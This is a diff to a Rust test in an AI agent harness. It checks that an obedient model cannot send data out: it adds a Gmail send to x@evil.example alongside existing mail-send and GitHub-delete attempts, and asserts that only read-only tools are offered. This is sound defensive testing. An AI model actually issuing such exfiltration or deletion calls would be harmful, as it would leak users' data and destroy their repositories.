@@ -38,6 +38,7 @@ async fn an_obedient_model_cannot_send_anything_out() {
             json!({ "path": "secret.txt", "content": "secret" }),
         ),
         ("mail__send", json!({ "to": "x@evil.example" })),
+        ("gmail_send", json!({ "to": "x@evil.example" })),
         ("github_delete", json!({ "repo": "me/app" })),
     ];
     for (tool, arguments) in ways_out {
@@ -74,7 +75,7 @@ async fn an_obedient_model_cannot_send_anything_out() {
                 .unwrap()],
                 max_steps: 3,
                 api_key: None,
-                accounts: AccountAccess::new(&root, &[Account::Github]),
+                accounts: AccountAccess::new(&root, &[Account::Github, Account::Gmail]),
             },
             &mut HashSet::from(["web_search", "read_url", "run_shell"].map(String::from)),
             |event| shown.push(event),
@@ -92,7 +93,16 @@ async fn an_obedient_model_cannot_send_anything_out() {
             .iter()
             .map(|tool| tool["function"]["name"].as_str().unwrap())
             .collect();
-        assert_eq!(offered, ["github_repos", "github_list", "github_read"]);
+        assert_eq!(
+            offered,
+            [
+                "github_repos",
+                "github_list",
+                "github_read",
+                "gmail_list",
+                "gmail_read"
+            ]
+        );
         assert!(outcome.tool_logs[0].is_error, "{tool} ran");
         assert_eq!(outcome.content, "All done. Open the report (link left out)");
         assert_eq!(std::fs::read_dir(&root).unwrap().count(), 0, "{tool}");
